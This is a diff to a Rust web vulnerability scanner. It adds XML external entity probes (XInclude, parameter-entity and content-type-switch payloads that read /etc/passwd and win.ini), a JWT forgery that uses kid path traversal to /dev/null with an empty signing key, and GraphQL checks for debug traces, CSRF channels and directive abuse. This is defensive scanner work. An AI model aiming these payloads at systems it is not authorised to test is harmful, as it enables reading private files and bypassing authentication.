@@ -65,15 +65,22 @@ fn report_at(sh: &Shared, req: &Req, point: String, flow_id: i64, h: Hit<'_>) {
 
 // ---- XXE -------------------------------------------------------------------------------------------------------
 
-/// The XML text with a DOCTYPE that declares `xxe` as `system_id` and the first text node replaced by `&xxe;`.
-fn with_entity(xml: &str, system_id: &str) -> Option<String> {
+/// The XML text without its declaration, `None` for a document that has a DOCTYPE or an entity already.
+fn xml_body(xml: &str) -> Option<&str> {
     if xml.contains("<!DOCTYPE") || xml.contains("<!ENTITY") {
         return None;
     }
-    let mut doc = xml.trim_start();
+    let doc = xml.trim_start();
     if doc.starts_with("<?xml") {
-        doc = doc.split_once("?>")?.1;
+        Some(doc.split_once("?>")?.1)
+    } else {
+        Some(doc)
     }
+}
+
+/// The XML body split around its first text node: everything up to and including the tag that opens it, and
+/// everything from the tag that closes it.
+fn split_text(doc: &str) -> Option<(&str, &str)> {
     let b = doc.as_bytes();
     let mut i = 0;
     while let Some(gt) = doc[i..].find('>').map(|p| p + i) {
@@ -81,15 +88,39 @@ fn with_entity(xml: &str, system_id: &str) -> Option<String> {
         let text = &doc[gt + 1..end];
         // Not a tag's own `?>` or `-->` and with something in it.
         if !text.trim().is_empty() && b[gt.saturating_sub(1)] != b'?' && b[gt.saturating_sub(1)] != b'-' {
-            return Some(format!(
-                "<?xml version=\"1.0\"?><!DOCTYPE bsn [<!ENTITY xxe SYSTEM \"{system_id}\">]>{}&xxe;{}",
-                &doc[..=gt],
-                &doc[end..]
-            ));
+            return Some((&doc[..=gt], &doc[end..]));
         }
         i = gt + 1;
     }
     None
+}
+
+/// The XML text with a DOCTYPE that declares `xxe` as `system_id` and the first text node replaced by `&xxe;`.
+fn with_entity(xml: &str, system_id: &str) -> Option<String> {
+    let (head, tail) = split_text(xml_body(xml)?)?;
+    Some(format!(
+        "<?xml version=\"1.0\"?><!DOCTYPE bsn [<!ENTITY xxe SYSTEM \"{system_id}\">]>{head}&xxe;{tail}"
+    ))
+}
+
+/// The XML text with the first text node replaced by an XInclude of `href` as text: it works where a parser refuses
+/// a DOCTYPE but still processes XInclude.
+fn with_xinclude(xml: &str, href: &str) -> Option<String> {
+    let (head, tail) = split_text(xml_body(xml)?)?;
+    Some(format!(
+        "<?xml version=\"1.0\"?>{head}<xi:include xmlns:xi=\"http://www.w3.org/2001/XInclude\" parse=\"text\" \
+         href=\"{href}\"/>{tail}"
+    ))
+}
+
+/// The XML text with a parameter entity for `system_id` declared and used in the DOCTYPE: some parsers refuse
+/// general external entities but still load this one (the answer only shows an error, never the file).
+fn with_parameter_entity(xml: &str, system_id: &str) -> Option<String> {
+    let doc = xml_body(xml)?;
+    split_text(doc)?;
+    Some(format!(
+        "<?xml version=\"1.0\"?><!DOCTYPE bsn [<!ENTITY % bsnp SYSTEM \"{system_id}\"> %bsnp;]>{doc}"
+    ))
 }
 
 const XXE_ERRORS: &[&str] = &[
@@ -104,60 +135,97 @@ const XXE_ERRORS: &[&str] = &[
 
 async fn xxe(sh: &Shared, req: &Req) {
     let ct = req.content_type();
-    if !ct.to_ascii_lowercase().contains("xml") {
-        return;
+    if ct.to_ascii_lowercase().contains("xml") {
+        xxe_xml(sh, req, &ct).await;
+    } else if matches!(req.method(), "POST" | "PUT" | "PATCH") && !req.bytes(None).is_empty() {
+        xxe_switch(sh, req).await;
     }
+}
+
+fn xxe_file_read(sh: &Shared, req: &Req, point: &str, a: &Answer, payload: String, how: &str, file: &str) {
+    report_at(
+        sh,
+        req,
+        point.into(),
+        a.flow_id,
+        Hit {
+            check: XXE,
+            title: "XML external entity injection (file read)",
+            severity: Severity::High,
+            confidence: Confidence::Certain,
+            payload,
+            detail: format!("{how} made the XML parser return {file}."),
+            remediation: "Turn off DTDs, external entities and XInclude in the XML parser.",
+            cwe: 611,
+        },
+    );
+}
+
+async fn xxe_xml(sh: &Shared, req: &Req, ct: &str) {
     let Some(body) = req.body_text() else { return };
     let send = |doc: String| {
-        let r = req.with_body(req.method(), &ct, &doc);
+        let r = req.with_body(req.method(), ct, &doc);
         async move { sh.send(&r, r.bytes(None)).await }
     };
     let mut files = vec!["file:///etc/passwd"];
     if sh.opts.strength != Strength::Low {
         files.push("file:///c:/windows/win.ini");
     }
-    for id in files {
+    for id in &files {
         let Some(doc) = with_entity(&body, id) else { return };
         let Some(a) = send(doc.clone()).await else { return };
         if let Some(file) = file_signature(&a.body) {
-            report_at(
-                sh,
-                req,
-                "xxe:file-read".into(),
-                a.flow_id,
-                Hit {
-                    check: XXE,
-                    title: "XML external entity injection (file read)",
-                    severity: Severity::High,
-                    confidence: Confidence::Certain,
-                    payload: doc,
-                    detail: format!("An external entity for `{id}` made the XML parser return {file}."),
-                    remediation: "Turn off DTDs and external entities in the XML parser.",
-                    cwe: 611,
-                },
-            );
+            let how = format!("An external entity for `{id}`");
+            xxe_file_read(sh, req, "xxe:file-read", &a, doc, &how, file);
+            return;
+        }
+    }
+    // XInclude: a parser that refuses a DOCTYPE may still include a file.
+    for id in &files {
+        let Some(doc) = with_xinclude(&body, id) else {
+            break;
+        };
+        let Some(a) = send(doc.clone()).await else { return };
+        if let Some(file) = file_signature(&a.body) {
+            let how = format!("An XInclude of `{id}`");
+            xxe_file_read(sh, req, "xxe:xinclude", &a, doc, &how, file);
             return;
         }
     }
     // A file that cannot exist: a parser that tries to load it says so.
     let missing = format!("file:///{}/nofile", sh.marker());
-    let Some(doc) = with_entity(&body, &missing) else {
-        return;
-    };
-    let Some(a) = send(doc.clone()).await else { return };
-    let low = a.body.to_ascii_lowercase();
-    if let Some(e) = XXE_ERRORS.iter().find(|e| low.contains(**e)) {
-        // The page must not say so for the document as it was sent.
-        let Some(base) = sh.send(req, req.bytes(None)).await else {
-            return;
+    let mut variants = vec![(
+        "xxe:entity-error",
+        with_entity(&body, &missing),
+        "An external entity",
+    )];
+    if sh.opts.strength != Strength::Low {
+        variants.push((
+            "xxe:parameter-entity-error",
+            with_parameter_entity(&body, &missing),
+            "A parameter entity",
+        ));
+    }
+    let mut base: Option<Answer> = None;
+    for (point, doc, what) in variants {
+        let Some(doc) = doc else { continue };
+        let Some(a) = send(doc.clone()).await else { return };
+        let low = a.body.to_ascii_lowercase();
+        let Some(e) = XXE_ERRORS.iter().find(|e| low.contains(**e)) else {
+            continue;
         };
-        if base.body.to_ascii_lowercase().contains(e) {
+        // The page must not say so for the document as it was sent.
+        if base.is_none() {
+            base = sh.send(req, req.bytes(None)).await;
+        }
+        let Some(b) = &base else { return };
+        if b.body.to_ascii_lowercase().contains(e) {
             return;
         }
         report_at(
             sh,
             req,
-            "xxe:entity-error".into(),
+            point.into(),
             a.flow_id,
             Hit {
                 check: XXE,
@@ -166,14 +234,41 @@ async fn xxe(sh: &Shared, req: &Req) {
                 confidence: Confidence::Firm,
                 payload: doc,
                 detail: format!(
-                    "An external entity for a file that does not exist made the parser answer \"{e}\" (status {}): \
-                     it tries to load external entities.",
+                    "{what} for a file that does not exist made the parser answer \"{e}\" (status {}): it tries \
+                     to load external entities.",
                     a.status
                 ),
                 remediation: "Turn off DTDs and external entities in the XML parser.",
                 cwe: 611,
             },
         );
+        return;
+    }
+}
+
+/// A request that carries JSON or a form, sent again as XML with an external entity: many frameworks pick the parser
+/// from the `Content-Type` and the XML one is rarely hardened. Only a system file in the answer counts.
+async fn xxe_switch(sh: &Shared, req: &Req) {
+    let ct = req.content_type().to_ascii_lowercase();
+    if !(ct.starts_with("application/json") || ct.starts_with("application/x-www-form-urlencoded")) {
+        return;
+    }
+    let mut files = vec!["file:///etc/passwd"];
+    if sh.opts.strength != Strength::Low {
+        files.push("file:///c:/windows/win.ini");
+    }
+    for id in files {
+        let doc =
+            format!("<?xml version=\"1.0\"?><!DOCTYPE bsn [<!ENTITY xxe SYSTEM \"{id}\">]><bsn>&xxe;</bsn>");
+        let r = req.with_body(req.method(), "application/xml", &doc);
+        let Some(a) = sh.send(&r, r.bytes(None)).await else {
+            return;
+        };
+        if let Some(file) = file_signature(&a.body) {
+            let how = format!("The request sent as `application/xml` with an external entity for `{id}`");
+            xxe_file_read(sh, req, "xxe:content-type-switch", &a, doc, &how, file);
+            return;
+        }
     }
 }
 
@@ -286,6 +381,39 @@ fn weak_secret(alg: &str, signing_input: &str, sig: &[u8]) -> Option<&'static st
         _ => None,
     }
 }
+
+/// How many probe documents and tokens `text` yields (for the fuzz target, which only needs it not to panic).
+pub(crate) fn probe_documents(text: &str) -> usize {
+    let docs = [
+        with_entity(text, "file:///x"),
+        with_xinclude(text, "file:///x"),
+        with_parameter_entity(text, "file:///x"),
+    ];
+    docs.iter().flatten().count() + tokens(text.as_bytes()).len()
+}
+
+/// The HMAC of `input` with `key` for an `HS256`, `HS384` or `HS512` algorithm name.
+fn hmac_sign(alg: &str, input: &str, key: &[u8]) -> Option<Vec<u8>> {
+    use hmac::{Hmac, KeyInit, Mac};
+    use sha2::{Sha256, Sha384, Sha512};
+    macro_rules! sign {
+        ($h:ty) => {{
+            let mut m = <Hmac<$h> as KeyInit>::new_from_slice(key).ok()?;
+            m.update(input.as_bytes());
+            Some(m.finalize().into_bytes().to_vec())
+        }};
+    }
+    match alg {
+        "HS256" => sign!(Sha256),
+        "HS384" => sign!(Sha384),
+        "HS512" => sign!(Sha512),
+        _ => None,
+    }
+}
+
+/// A file that is empty on the systems that have it, so a server that reads the key from the path in `kid` verifies
+/// the signature with an empty key.
+const KID_EMPTY_KEY: &str = "../../../../../../../../dev/null";
 
 /// JWTs written in the request (a header, a cookie, a value), at most two.
 fn tokens(raw: &[u8]) -> Vec<String> {
@@ -401,6 +529,50 @@ async fn jwt(sh: &Shared, req: &Req) {
                     },
                 );
                 continue;
+            }
+        }
+        // `kid` read as a path: the key becomes an empty file, which the scanner can sign with.
+        if let Some(kid) = head["kid"].as_str().map(str::to_string)
+            && kid != KID_EMPTY_KEY
+        {
+            let alg = if alg.starts_with("HS") {
+                alg.as_str()
+            } else {
+                "HS256"
+            };
+            let mut forged_head = head.clone();
+            forged_head["kid"] = json!(KID_EMPTY_KEY);
+            forged_head["alg"] = json!(alg);
+            let input = format!("{}.{p}", B64.encode(forged_head.to_string()));
+            if let Some(sig) = hmac_sign(alg, &input, b"") {
+                let forged = format!("{input}.{}", B64.encode(sig));
+                let Some(a) = sh.send(req, replace(&raw, &tok, &forged)).await else {
+                    return;
+                };
+                if accepted(&a) {
+                    report_at(
+                        sh,
+                        req,
+                        "jwt:kid-injection".into(),
+                        a.flow_id,
+                        Hit {
+                            check: JWT,
+                            title: "JWT key chosen by the token (kid path traversal)",
+                            severity: Severity::High,
+                            confidence: Confidence::Firm,
+                            payload: forged,
+                            detail: format!(
+                                "A token whose `kid` header is `{KID_EMPTY_KEY}` and which is signed with an empty \
+                                 key got the same answer (status {}) as the original: the server reads the \
+                                 verification key from the path in `kid`, so anyone can sign tokens.",
+                                a.status
+                            ),
+                            remediation: "Look `kid` up in a fixed table of keys; never use it as a file name or in \
+                                          a query.",
+                            cwe: 22,
+                        },
+                    );
+                }
             }
         }
         let mut algs = vec!["none"];
@@ -703,6 +875,90 @@ async fn graphql(sh: &Shared, req: &Req) {
              per-request rate limits (brute force of logins or one-time codes)."
                 .into(),
             "Turn batching off, or count each query in a batch against the rate limit.",
+        );
+    }
+    // Does the endpoint talk back with a trace? A syntax error is the probe; the plain query must not show it.
+    if let Some(a) = ask(r#"{"query":"{ __typename "}"#.into()).await {
+        let low = a.body.to_ascii_lowercase();
+        let marks = [
+            "stacktrace",
+            "stack_trace",
+            "traceback (most recent call last)",
+            "\"exception\"",
+            "node_modules/",
+            ".java:",
+            ".rb:",
+            "at com.",
+            "at org.",
+        ];
+        if let Some(m) = marks.iter().find(|m| low.contains(**m))
+            && !t.body.to_ascii_lowercase().contains(*m)
+        {
+            hit(
+                "debug-errors",
+                &a,
+                "GraphQL errors show a stack trace",
+                Severity::Low,
+                format!(
+                    "A query with a syntax error was answered with debug detail (\"{m}\", status {}): file names, \
+                     class names and library versions help an attacker.",
+                    a.status
+                ),
+                "Return only a message in production (turn off debug mode and stack traces in the GraphQL server).",
+            );
+        }
+    }
+    // The same endpoint through the two ways a browser can send without a preflight: a CSRF channel.
+    let q = "{ __typename }";
+    let g = req.with_query("query", q);
+    if let Some(a) = sh.send(&g, g.bytes(None)).await
+        && a.body.contains("\"data\"")
+        && a.body.contains("__typename")
+    {
+        hit(
+            "get",
+            &a,
+            "GraphQL queries accepted over GET",
+            Severity::Low,
+            "The endpoint answered a query sent in the URL: it can be cached and logged with its query, and a \
+             page on another site can send it with a plain link or image (and a mutation, if GET is not limited \
+             to queries)."
+                .into(),
+            "Accept only POST with `application/json`, and reject mutations over GET.",
+        );
+    }
+    let form = format!("query={}", crate::points::enc(q));
+    let f = req.with_body("POST", "application/x-www-form-urlencoded", &form);
+    if let Some(a) = sh.send(&f, f.bytes(None)).await
+        && a.body.contains("\"data\"")
+        && a.body.contains("__typename")
+    {
+        hit(
+            "form-post",
+            &a,
+            "GraphQL accepts form-encoded requests",
+            Severity::Low,
+            "A query sent as `application/x-www-form-urlencoded` was answered: another site can make a browser \
+             send it without a CORS preflight, so cross-site request forgery protection that relies on JSON \
+             does not hold."
+                .into(),
+            "Accept only `application/json`, and require a custom header or a CSRF token.",
+        );
+    }
+    let directives = "@include(if: true) ".repeat(25);
+    if let Some(a) = ask(json!({"query": format!("{{ __typename {directives}}}")}).to_string()).await
+        && a.body.contains("\"data\"")
+        && a.body.contains("__typename")
+    {
+        hit(
+            "directives",
+            &a,
+            "GraphQL directives not limited",
+            Severity::Low,
+            "A field with the same directive repeated 25 times was answered: the endpoint does not limit \
+             directives, which can be used to make one query expensive."
+                .into(),
+            "Limit the number of directives per field, and the cost of a query.",
         );
     }
     let aliases: String = (1..=25).map(|n| format!("a{n}:__typename ")).collect();
@@ -1022,6 +1278,32 @@ mod tests {
         assert!(d.contains("SYSTEM \"file:///etc/passwd\""));
         assert!(with_entity("<a><!DOCTYPE x></a>", "x").is_none());
         assert!(with_entity("<a/>", "x").is_none());
+    }
+
+    #[test]
+    fn xinclude_and_parameter_entity_documents() {
+        let x = "<?xml version=\"1.0\"?><order><item>book</item></order>";
+        let d = with_xinclude(x, "file:///etc/passwd").unwrap();
+        assert!(
+            d.contains("<item><xi:include") && d.contains("href=\"file:///etc/passwd\"/></item>"),
+            "{d}"
+        );
+        assert!(!d.contains("DOCTYPE"));
+        let d = with_parameter_entity(x, "file:///nope").unwrap();
+        assert!(
+            d.contains("<!ENTITY % bsnp SYSTEM \"file:///nope\"> %bsnp;]><order>"),
+            "{d}"
+        );
+        assert!(with_xinclude("<!DOCTYPE a><a>x</a>", "x").is_none());
+        assert!(with_parameter_entity("<a/>", "x").is_none());
+    }
+
+    #[test]
+    fn hmac_signing_matches_a_known_value() {
+        // RFC 4231 test case 2, truncated to the first bytes.
+        let sig = hmac_sign("HS256", "what do ya want for nothing?", b"Jefe").unwrap();
+        assert_eq!(&sig[..4], &[0x5b, 0xdc, 0xc1, 0x46]);
+        assert!(hmac_sign("RS256", "x", b"").is_none());
     }
 
     #[test]
